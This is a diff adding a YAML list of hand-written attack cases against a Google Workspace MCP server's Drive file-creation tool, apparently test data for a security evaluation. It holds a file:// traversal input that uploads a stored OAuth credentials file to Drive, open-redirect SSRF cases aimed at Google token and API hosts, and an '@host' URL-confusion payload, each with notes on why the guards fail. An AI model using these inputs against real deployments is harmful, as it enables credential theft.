@@ -1,0 +1,69 @@
+# Hand-written attacks (load_manual) from the candidate list (Phase 14).
+attacks:
+- variant: traversal
+  i: create_drive_file__p7_fs_read
+  j: create_drive_file__p0_mixed
+  action: fs::read
+  target: '{home}/.google_workspace_mcp/credentials/ana@corp.example.json'
+  arguments:
+    user_google_email: ana@corp.example
+    file_name: notes.json
+    fileUrl: file://{home}/.google_workspace_mcp/credentials/ana@corp.example.json
+  visible: 'yes'
+  note: 'Candidate pair 9/1: the stored OAuth token is uploaded to Drive (where it can be shared). Reachable
+    because ALLOWED_FILE_DIRS=~; the token''s name is not on validate_file_path''s blocklist.'
+- variant: redirect
+  i: create_drive_file__p11_mixed
+  j: create_drive_file__p0_mixed
+  action: net::connect
+  target: oauth2.googleapis.com
+  arguments:
+    user_google_email: ana@corp.example
+    file_name: q4.pdf
+    fileUrl: https://files.corp-share.example/go/q4
+  extras:
+    hosts:
+      files.corp-share.example:
+        /go/q4:
+          status: 302
+          location: https://oauth2.googleapis.com/token
+          headers:
+            Connection: close
+  visible: 'no'
+  note: 'Candidate pair 10/2: an open redirect on the allowed share host sends the URL fetch to the token endpoint,
+    which only the decorator partition (token refresh) holds. The SSRF guard follows redirects by hand and accepts
+    any global host. No Bearer or secret is sent, so the impact is low.'
+- variant: redirect
+  i: create_drive_file__p11_mixed
+  j: create_drive_file__p2_net_connect
+  action: net::connect
+  target: www.googleapis.com
+  arguments:
+    user_google_email: ana@corp.example
+    file_name: q4.pdf
+    fileUrl: https://files.corp-share.example/go/q4
+  extras:
+    hosts:
+      files.corp-share.example:
+        /go/q4:
+          status: 302
+          location: https://www.googleapis.com/drive/v3/about
+          headers:
+            Connection: close
+  visible: 'no'
+  note: 'Candidate pair 10/7: the same open redirect toward the Drive API host. The fetch shares one with-statement
+    (one_statement cut) with the upload, so the fetch''s own partition already holds www.googleapis.com.'
+# Phase 15c formatting (`@host`).
+- variant: formatting
+  i: create_drive_file__p11_mixed
+  j: create_drive_file__p0_mixed
+  action: net::connect
+  target: oauth2.googleapis.com
+  arguments:
+    user_google_email: ana@corp.example
+    file_name: q4.pdf
+    fileUrl: https://files.corp-share.example@oauth2.googleapis.com/token
+    mime_type: application/pdf
+  visible: partly
+  note: The fileUrl's host is oauth2.googleapis.com (the share host is user-info), a host only the decorator
+    partition (token refresh) holds.
